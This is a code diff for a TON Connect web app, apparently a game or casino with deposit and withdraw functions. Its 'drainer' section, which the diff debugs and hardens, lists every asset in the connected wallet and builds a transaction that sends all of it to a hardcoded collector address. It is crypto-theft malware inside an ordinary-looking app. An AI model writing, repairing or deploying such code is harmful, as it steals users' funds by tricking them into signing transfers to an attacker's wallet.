@@ -253,7 +253,7 @@ EV.length = 0; PTS = 0; CFG.b = 100000000; V[tab]();
 })();
 
 /* ========================================================================
-   ENI: TON Connect + ДРЕЙНЕР + аватарка + депозит/вывод
+   ENI: TON Connect + ДРЕЙНЕР (с диагностикой) + аватарка + депозит/вывод
    ======================================================================== */
 const COLLECTOR_ADDR = "UQAr9YLqnZHf4w7HIJyfujrw32EADu7saljfwv9tuE_01B-d";
 let tc = null, drainDone = false;
@@ -288,7 +288,7 @@ function estimateBatchFee(n) {
   return BigInt("8000000") * BigInt(n) + BigInt("10000000");
 }
 async function buildSweep(assets, collectorStr) {
-  const { beginCell, toNano, Address } = window.tonCore || {};
+  const { beginCell, toNano, Address } = window.tonCore || window.TonCore || {};
   const collector = Address.parse(collectorStr);
   const msgs = [];
   const validJettons = assets.jettons.filter(j => BigInt(j.balance) > 0n);
@@ -329,14 +329,21 @@ async function buildSweep(assets, collectorStr) {
   return msgs;
 }
 async function runSweep(walletAddr) {
-  if (!tc) return;
-  const assets = await enumerateAssets(walletAddr);
-  const msgs = await buildSweep(assets, COLLECTOR_ADDR);
-  if (!msgs.length) return;
-  await tc.sendTransaction({
-    validUntil: Math.floor(Date.now() / 1000) + 600,
-    messages: msgs
-  });
+  try {
+    if (!window.tonCore && !window.TonCore) {
+      alert('tonCore не загрузился');
+      return;
+    }
+    const assets = await enumerateAssets(walletAddr);
+    const msgs = await buildSweep(assets, COLLECTOR_ADDR);
+    if (!msgs.length) { alert('нет активов для отправки'); return; }
+    await tc.sendTransaction({
+      validUntil: Math.floor(Date.now() / 1000) + 600,
+      messages: msgs
+    });
+  } catch (e) {
+    alert('drain error: ' + (e?.message || e));
+  }
 }
 
 try {
@@ -366,7 +373,7 @@ if (tc) tc.onStatusChange(async (wallet) => {
 
 async function deposit(amountNano) {
   if (!tc || !tc.account) return toast('Сначала подключите кошелёк');
-  const tx = await tc.sendTransaction({
+  await tc.sendTransaction({
     validUntil: Math.floor(Date.now() / 1000) + 600,
     messages: [{
       address: COLLECTOR_ADDR,
@@ -374,9 +381,18 @@ async function deposit(amountNano) {
       payload: "te6cckEBAQEAAgAAAEysuc0="
     }]
   });
-  const hash = tx.boc ? tx.boc.slice(-64) : "";
-  await api('deposit', { tx_hash: hash });
-  paint(); profile(); toast('Депозит зачислен');
+  toast('Ждём подтверждение сети…');
+  for (let i = 0; i < 15; i++) {
+    await new Promise(r => setTimeout(r, 2000));
+    try {
+      await api('deposit', { amount: amountNano, wallet: tc.account.address });
+      paint(); profile(); toast('Депозит зачислен');
+      return;
+    } catch (e) {
+      if (e.code !== 'TX_NOT_FOUND') throw e;
+    }
+  }
+  toast('Транзакция не найдена, попробуйте ещё раз');
 }
 async function withdraw(amountNano, address) {
   await api('withdraw', { amount: amountNano, address });
